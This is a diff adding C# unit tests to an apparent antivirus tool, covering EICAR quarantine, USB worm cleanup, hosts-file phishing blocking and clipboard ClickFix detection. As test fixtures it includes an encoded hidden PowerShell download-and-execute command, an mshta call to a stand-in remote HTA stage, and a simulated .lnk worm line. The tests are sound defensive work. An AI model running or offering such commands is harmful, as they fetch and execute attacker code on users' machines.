@@ -2195,6 +2195,164 @@ Verify SHA-256 in SHA256SUMS.txt
         }
     }
 
+    // =========================================================================
+    // 39. v2.0.0 AUTO-NEUTRALIZE GUARD & STRICT WINDOWS OS BINARY SAFETY
+    // =========================================================================
+    [Fact]
+    public async Task Test39_V2AutoNeutralizeGuard_QuarantinesConfirmedThreat_AndBlocksProtectedOsBinaries()
+    {
+        var tempRoot = Path.Combine(Path.GetTempPath(), $"kp_test39_{Guid.NewGuid():N}");
+        Directory.CreateDirectory(tempRoot);
+
+        try
+        {
+            var qMgr = new QuarantineManager(Path.Combine(tempRoot, "Vault"));
+            var guard = new AutoNeutralizeGuard { IsAutoNeutralizeEnabled = true };
+
+            // 1. Confirmed EICAR threat is auto-neutralized into encrypted .kpq vault
+            string eicarPath = Path.Combine(tempRoot, "auto_eicar.txt");
+            await File.WriteAllTextAsync(eicarPath, BuildEicarString());
+            var pipeline = new ModularScanPipeline();
+            var scan = await pipeline.ScanSingleFileAsync(eicarPath);
+            var eicarFinding = Assert.Single(scan.Findings);
+
+            var res = await guard.TryNeutralizeThreatAsync(eicarFinding, qMgr, isConfirmedOrUsbThreat: true);
+            Assert.True(res.Neutralized);
+            Assert.True(res.Quarantined);
+            Assert.False(res.BlockedByOsSafetyGuard);
+            Assert.False(File.Exists(eicarPath));
+
+            // 2. Protected Windows OS path is STRICTLY refused
+            var osFinding = eicarFinding with { FilePath = @"C:\Windows\System32\svchost.exe", FileName = "svchost.exe" };
+            var osRes = await guard.TryNeutralizeThreatAsync(osFinding, qMgr, isConfirmedOrUsbThreat: true);
+            Assert.False(osRes.Neutralized);
+            Assert.True(osRes.BlockedByOsSafetyGuard);
+        }
+        finally
+        {
+            Directory.Delete(tempRoot, recursive: true);
+        }
+    }
+
+    // =========================================================================
+    // 40. v2.0.0 USB AUTO-HEAL (QUARANTINE .LNK + UNHIDE FOLDERS) & USB VACCINE
+    // =========================================================================
+    [Fact]
+    public async Task Test40_V2UsbAutoHealAndVaccine_QuarantinesShortcutWorm_UnhidesFolders_AndVaccinatesDrive()
+    {
+        var tempUsb = Path.Combine(Path.GetTempPath(), $"kp_test40_usb_{Guid.NewGuid():N}");
+        Directory.CreateDirectory(tempUsb);
+
+        try
+        {
+            // Simulated USB shortcut worm (.lnk) + hidden user folder
+            string lnkWorm = Path.Combine(tempUsb, "MyDocs.lnk");
+            await File.WriteAllTextAsync(lnkWorm, "LNK_SIM cmd.exe /c start payload.vbs");
+
+            string hiddenUserDir = Path.Combine(tempUsb, "FamilyPhotos");
+            Directory.CreateDirectory(hiddenUserDir);
+            new DirectoryInfo(hiddenUserDir).Attributes |= FileAttributes.Hidden;
+
+            var pipeline = new ModularScanPipeline();
+            var qMgr = new QuarantineManager(Path.Combine(Path.GetTempPath(), $"kp_test40_q_{Guid.NewGuid():N}"));
+
+            var healReport = await UsbAutoHealAndVaccineGuard.ScanAndAutoHealUsbDriveAsync(
+                tempUsb, pipeline, qMgr, autoQuarantineThreats: true);
+
+            Assert.True(healReport.ThreatsDetected >= 1);
+            Assert.True(healReport.ThreatsQuarantined >= 1);
+            Assert.False(File.Exists(lnkWorm));
+            Assert.Contains(hiddenUserDir, healReport.UnhiddenUserFolders);
+            Assert.Equal(0, (int)(new DirectoryInfo(hiddenUserDir).Attributes & FileAttributes.Hidden));
+
+            // Vaccinate USB drive with protected autorun.inf guard folder & verify clean removal
+            var vaccine = UsbAutoHealAndVaccineGuard.VaccinateUsbDrive(tempUsb);
+            Assert.True(vaccine.IsVaccinated);
+            Assert.True(UsbAutoHealAndVaccineGuard.IsUsbDriveVaccinated(tempUsb));
+            Assert.True(Directory.Exists(Path.Combine(tempUsb, "autorun.inf")));
+
+            Assert.True(UsbAutoHealAndVaccineGuard.RemoveUsbVaccine(tempUsb));
+            Assert.False(UsbAutoHealAndVaccineGuard.IsUsbDriveVaccinated(tempUsb));
+        }
+        finally
+        {
+            UsbAutoHealAndVaccineGuard.RemoveUsbVaccine(tempUsb);
+            Directory.Delete(tempUsb, recursive: true);
+        }
+    }
+
+    // =========================================================================
+    // 41. v2.0.0 REVERSIBLE WINDOWS HOSTS MALWARE/PHISHING BLOCKER & RESTORE
+    // =========================================================================
+    [Fact]
+    public async Task Test41_V2WindowsHostsBlocker_AppliesManagedBlock_PreservesUserEntries_AndRestoresBackup()
+    {
+        var tempRoot = Path.Combine(Path.GetTempPath(), $"kp_test41_{Guid.NewGuid():N}");
+        Directory.CreateDirectory(tempRoot);
+
+        try
+        {
+            string fakeHosts = Path.Combine(tempRoot, "hosts");
+            string originalHosts = "# Local hosts\n127.0.0.1 localhost\n127.0.0.1 dev.local\n";
+            await File.WriteAllTextAsync(fakeHosts, originalHosts);
+
+            var blocker = new WindowsHostsMalwareBlocker(fakeHosts);
+            var statusBefore = blocker.GetStatus();
+            Assert.False(statusBefore.IsProtectionActive);
+
+            var statusAfter = await blocker.ApplyMalwareBlockListAsync(userConfirmed: true);
+            Assert.True(statusAfter.IsProtectionActive);
+            Assert.True(statusAfter.HasBackupFile);
+            Assert.Equal(WindowsHostsMalwareBlocker.DefaultMaliciousPhishingDomains.Count, statusAfter.ManagedBlockedDomainCount);
+
+            string updatedText = await File.ReadAllTextAsync(fakeHosts);
+            Assert.Contains("127.0.0.1 dev.local", updatedText);
+            Assert.Contains("0.0.0.0 phishing-login-verify.kiron-test.invalid", updatedText);
+            var parsedDomains = WindowsHostsMalwareBlocker.ParseManagedBlockedDomains(updatedText);
+            Assert.Contains("phishing-login-verify.kiron-test.invalid", parsedDomains);
+
+            // One-click restore returns exact original hosts content
+            var restoredStatus = await blocker.RemoveManagedBlockOrRestoreAsync(restoreOriginalBackup: true);
+            Assert.False(restoredStatus.IsProtectionActive);
+            Assert.Equal(originalHosts, await File.ReadAllTextAsync(fakeHosts));
+        }
+        finally
+        {
+            Directory.Delete(tempRoot, recursive: true);
+        }
+    }
+
+    // =========================================================================
+    // 42. v2.0.0 CLIPBOARD CLICKFIX GUARD & SYSTEM SECURITY HARDENING AUDITOR
+    // =========================================================================
+    [Fact]
+    public void Test42_V2ClipboardClickFixGuard_And_SystemSecurityHardeningAuditor()
+    {
+        // 1. ClickFix fake-CAPTCHA PowerShell & MSHTA attacks flagged critically
+        var psAttack = ClipboardClickFixGuard.InspectClipboardText("powershell.exe -w hidden -enc SQBFAFgAIAAoAGkAcgBtACAAaAB0AHQAcAA6AC8ALwBlAHYAaQBsACkA");
+        Assert.True(psAttack.IsSuspicious);
+        Assert.Equal("CRITICAL", psAttack.Severity);
+        Assert.True(psAttack.RecommendClearClipboard);
+
+        var mshtaAttack = ClipboardClickFixGuard.InspectClipboardText("mshta https://captcha-verify.invalid/stage.hta");
+        Assert.True(mshtaAttack.IsSuspicious);
+        Assert.Equal("CLICKFIX_MSHTA_PAYLOAD", mshtaAttack.Category);
+
+        // 2. Normal user text stays completely clean
+        var cleanText = ClipboardClickFixGuard.InspectClipboardText("Meeting notes for Q2 product launch at 3:00 PM.");
+        Assert.False(cleanText.IsSuspicious);
+        Assert.Equal("CLEAN", cleanText.Severity);
+
+        // 3. System Security Hardening Auditor returns structured checks cleanly
+        var auditor = new SystemSecurityHardeningAuditor();
+        var checks = auditor.RunHardeningAudit();
+        Assert.Equal(4, checks.Count);
+        Assert.Contains(checks, c => c.CheckId == "HARDEN-FILE-EXT");
+        Assert.Contains(checks, c => c.CheckId == "HARDEN-USB-AUTORUN");
+        Assert.Contains(checks, c => c.CheckId == "HARDEN-DEFENDER-COEXIST");
+        Assert.Contains(checks, c => c.CheckId == "HARDEN-UAC");
+    }
+
     private sealed class SynchronousProgress : IProgress<ScanProgressUpdate>
     {
         private readonly List<ScanProgressUpdate> _sink;
